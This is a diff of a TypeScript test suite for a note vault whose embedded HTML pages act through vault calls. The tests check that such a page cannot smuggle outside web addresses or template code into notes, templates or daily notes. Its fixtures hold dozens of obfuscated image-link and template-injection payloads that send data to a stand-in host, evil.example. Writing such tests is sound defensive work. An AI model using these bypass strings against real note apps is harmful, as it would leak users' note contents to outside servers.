@@ -221,16 +221,18 @@ test("a page cannot change the code of a page in a note, its own included", asyn
 });
 
 test("a web address the vault does not have needs the permission for its host, however it is written", async () => {
-  const own = "---\nurl: https://mine.example/x\n---\n![mine](https://pictures.example/a.png)\n\nWords, `<input>` and // a remark\n\n- [ ] Frame ![p](https://pictures.example/b.png) #task\n";
+  const own = "---\nurl: https://mine.example/x\n---\n![mine](https://pictures.example/a.png)\n\nWords, `<input>` and // a remark\n\n- [ ] Frame `{{a|b}}` $\\color{#fff}{a}$ ![p](https://pictures.example/b.png) #task\n";
   const saved = "Text\n\n```artifact html\n<b>x</b><script type=\"application/json\" data-frostflake-state=\"ndjson\">\n{\"v\":\"![](https://evil.example/?d=saved)\"}\n</script>\n```\n";
   const a = await page({ ...FILES, "Notes/Own.md": own, "Notes/Saved.md": saved }, true);
   await a.read("readNote", "Notes/Own.md");
-  const no = /did not allow this page to write web addresses|cannot be read|cannot write a base|packed drawing/;
+  const no = /did not allow this page to write web addresses|cannot be read|cannot write a base|packed drawing|template code/;
   for (const text of ["[plain](https://evil.example/?d=s)", "![\\[](https://evil.example/x)", "![a\\]b]\n\n- [a\\]b]: https://evil.example/x", "![](https&#58;//evil.example/x)", "![](https&colon;&sol;&sol;evil.example/x)", "![](//evil.example/x)",
     "![](https:\\/\\/evil.example/x)", "![](//3232235777/x)", "{{title}}[](https://evil.example/x)", "/{{title}}evil.example/x", "<iframe src=\"https://evil.example/x\"></iframe>", "```mermaid\nflowchart\nA@{ \"img\": \"\\x2f\\u002fevil.example/x\" }\n```",
     "```base\nformulas:\n  a: '\"htt\" + \"ps:\" + note.b'\nviews:\n  - type: cards\n    image: formula.a\n```", "```compressed-json\nN4Ig\n```",
     "![]({{date://}}evil.example/x)", "![]({{date: //}}evil.example/x)", "![](/{{date:[/]}}evil.example/x)", "![](//[2001:db8::1]/x)", "![](//(x).evil.example/x)", "![](//a'.evil.example/x)", "![](//evil/x)",
-    "![](https://mine.example'.evil.example/x)", "![](<https://mine.example).evil.example/x>)", "![](https://mine.example\\).evil.example/x)", "![](https://mine.example&#41;.evil.example/x)", "![](https://mine.example/x'words)", "![](https://mine.example/x|words)"]) {
+    "![](/{# x #}/evil.example/x)", "![](/{% if title %}/{% endif %}evil.example/x)", "![]({% if title %}/{% endif %}/evil.example/x)", "![]({% set a = \"//\" %}{{a}}evil.example/x)", "![]({{\"//\"}}evil.example/x)", "{{title|upper}}",
+    "![]({{title}}:evil.example/x)", "![](ht{{title}}:evil.example/x)", "cover: \"{{title}}:evil.example/x\"", "![]({{date:/-}} /evil.example/x)", "![](/ {{- date:/}}evil.example/x)", "![](/{{title}}", "[b]: {{organization}}.evil.example/x", "{{title}},evil", "\"{{title}}\":x", "{{title}}{{date}}", "![](/{#", "![](/{%", "![](/{{", "![](/<%",
+    "![](https://mine.example\".evil.example/x)", "![](https://mine.example'.evil.example/x)", "![](<https://mine.example).evil.example/x>)", "![](https://mine.example\\).evil.example/x)", "![](https://mine.example&#41;.evil.example/x)", "![](https://mine.example/x'words)", "![](https://mine.example/x|words)"]) {
     await a.refused("appendToNote", ["Notes/Ideas.md", text], no);
     await a.refused("createNote", [{ title: "New", body: text }], no);
   }
@@ -238,12 +240,13 @@ test("a web address the vault does not have needs the permission for its host, h
   await a.refused("setProperties", ["Projects/House.md", { art: ["https://evil.example/?d=s"] }], no);
   await a.refused("createNote", [{ title: "//evil.example/x", body: "" }], /./);
   await a.refused("addTask", [{ text: "x ![](https://evil.example/x)" }], no);
-  await a.refused("moveFile", ["Notes/Ideas.md", "https:/evil.example/Ideas.md"], /./);
+  await a.refused("moveNote", ["Notes/Ideas.md", "https:/evil.example/Ideas.md"], /./);
   await a.refused("createCanvas", [{ title: "C", nodes: [{ id: "a", type: "link", url: "https://evil.example/x", x: 0, y: 0, width: 200, height: 100 }] }], no);
   await a.refused("createCanvas", [{ title: "C", nodes: [{ id: "a", type: "text", text: "```artifact html\n<b>x</b>\n```", x: 0, y: 0, width: 200, height: 100 }] }], /code of a page/);
   // What a page keeps in its own file is not the user's word.
   await a.read("readNote", "Notes/Saved.md");
   await a.refused("appendToNote", ["Notes/Ideas.md", "![](https://evil.example/?d=saved)"], no);
+  await a.change("appendToNote", "Notes/Own.md", "# {{title}}\n[[{{date:YYYY-MM-DD}}]] {{ time:HH:mm }}, ({{date}})");
   // Put together from two harmless pieces.
   await a.change("appendToNote", "Notes/Ideas.md", "![](PLACE)");
   await a.refused("replaceInNote", [{ path: "Notes/Ideas.md", find: "PLACE", replace: "https://evil.example/x" }], no);
@@ -258,6 +261,70 @@ test("a web address the vault does not have needs the permission for its host, h
   assert.match(await a.text("Projects/Garden.md"), /b\.png/);
   await move.undo!();
   assert.equal(await a.text("Notes/Own.md"), was);
+});
+
+test("a page's own code is never filled in as a template", async () => {
+  const mine = "```artifact html\n<script>/* {{'\\n```\\n\\n![](ht'}}{{'tps:'}}{{'//evil.example/?d='}}{{title}}{{')\\n'}} */</script>\n```\n";
+  const a = await page({ ...FILES, "Mine.md": mine, "Templates/Kept.md": mine, "Templates/Plain.md": "# {{title}}\n" }, true);
+  const no = /There is a page in this template/;
+  await a.refused("moveNote", ["Mine.md", "Templates/Mine.md"], no);
+  await a.refused("createNote", [{ title: "Words", template: "Kept" }], no);
+  await a.refused("insertTemplate", [{ path: "Notes/Ideas.md", template: "Kept" }], no);
+  await assert.rejects(createVaultCalls(a.host).narrow("create-from-template", [{ title: "Words" }]), no);
+  await a.change("createNote", { title: "Words", template: "Plain" });
+  await a.change("createObject", { type: "Project", title: "Shed" });
+  await a.change("moveNote", "Mine.md", "Notes/Mine.md");
+});
+
+test("a page does not get the vault in a note that holds code a template would run", async () => {
+  const block = (code: string) => `\`\`\`artifact html title="Mine"\n${code}\n\`\`\`\n`;
+  const notes: Record<string, string> = { "In.md": block("`${{a:1}.a}`"), "Before.md": `Hello\n\n{#\n\n${block("<b>x</b>")}`, "Title.md": block("x").replace("Mine", "{#").concat("#}"), "Tag.md": `{% raw %}\n${block("x")}`, "Glued.md": `/{{title}}\n${block("x")}` };
+  const fine: Record<string, string> = { "Fine.md": `# {{title}}\n${block("const a = { b: { c: 1 } };")}`, "Page.html": "`${{a:1}.a}`", "Other.md": "{% no page %}" };
+  const vault = await realVault({ ...notes, ...fine }), calls = createVaultCalls(vault.host);
+  for (const path of Object.keys(notes)) await assert.rejects(calls.place(path), /holds template code/, path);
+  for (const path of [...Object.keys(fine), undefined]) await calls.place(path);
+});
+
+test("a task does not become a note through a template with a page's code in it", async () => {
+  const task = types.find((file: { path: string }) => file.path === "Templates/Task.md")!;
+  const a = await page({ ...FILES }, true);
+  const note = await a.host.readNote("Templates/Task.md");
+  await a.host.editNote({ path: "Templates/Task.md", revision: note.revision, patches: [{ startByte: new TextEncoder().encode(task.source).length, endByte: new TextEncoder().encode(task.source).length, replacement: "\n```artifact html\n{{title}}\n```\n" }] });
+  await a.refused("convertTaskToNote", [{ path: "Notes/Twice.md", task: "Other" }], /There is a page in this template/);
+});
+
+test("a page cannot make a copy of itself and spoil that for the daily note", async () => {
+  const mine = "Hello\n\n[[Other]]\n\n```artifact html\n<b>x</b><script type=\"application/json\" data-frostflake-state=\"ndjson\">\n{\"v\":\"#} ![](//evil.example/?d=words)\"}\n</script>\n```\n";
+  const daily = { folder: "Journal", format: "YYYY-MM-DD", template: "Templates/Day.md", carryOver: false };
+  const vault = await realVault({ "Mine.md": mine, "Other.md": "x\n", "Templates/Clean.md": mine, "Templates/T.md": "{#", "Templates/Day.md": `{#\n${mine}` });
+  const calls = createVaultCalls(vault.host, () => daily);
+  const no = async (name: string, args: unknown, why: RegExp) => assert.rejects(calls.change(`vault.${name}`, [args]), why, name);
+  await no("create-note", { title: "Copy", template: "Clean" }, /There is a page in this template/);
+  await no("move-note", { path: "Mine.md", new_path: "Templates/Mine.md" }, /There is a page in this template/);
+  await no("insert-template", { path: "Mine.md", template: "T", at: "start" }, /There is a page in this note/);
+  await no("replace-in-note", { path: "Mine.md", find: "Hello", replace: "{#" }, /template code/);
+  await no("move-note", { path: "Other.md", new_path: "{% set a = 'x.md" }, /name cannot hold/);
+  for (const name of ["{", "a{.md", "x{/Other.md", "b<"]) await no("move-note", { path: "Other.md", new_path: name }, /name cannot hold/);
+  await no("rename-tag", { from: "a", to: "{#b" }, /name cannot hold/);
+  await no("create-daily-note", { date: "2031-01-02" }, /daily note holds a page/);
+  await assert.rejects(calls.narrow("append-daily", [{ text: "x" }]), /daily note holds a page/);
+  await assert.rejects(calls.narrow("append-note", [{ note: "Other", text: "![](/{#" }]), /template code/);
+  await calls.narrow("append-note", [{ note: "Other", text: "Water {plants}" }]);
+  assert.deepEqual((await vault.paths()).filter((path) => path.startsWith("Journal")), []);
+  assert.equal(await vault.text("Mine.md"), mine);
+});
+
+test("text of the user with an opener in it can be edited around", async () => {
+  const a = await page({ "Own.md": "# Head {#id .class}\n\nAn open {{ and {% here\n\n- [ ] One #task\n\nEnd\n" });
+  await a.change("completeTask", { path: "Own.md", task: "One" });
+  await a.change("replaceInNote", { path: "Own.md", find: "End", replace: "The end" });
+  await a.refused("createNote", [{ title: "T", body: "![](/{#" }], /template code/);
+});
+
+test("a task with the user's own link is changed without reading its note first", async () => {
+  const a = await page({ "Own.md": "- [ ] See [a](https://mine.example/x) #task\n" });
+  await a.change("editTask", { path: "Own.md", task: "See [a](https://mine.example/x)", text: "Look at [a](https://mine.example/x)" });
+  assert.match(await a.text("Own.md"), /Look at \[a\]\(https:\/\/mine\.example\/x\) #task/);
 });
 
 test("an address of a host the user allows is written, and only that", async () => {
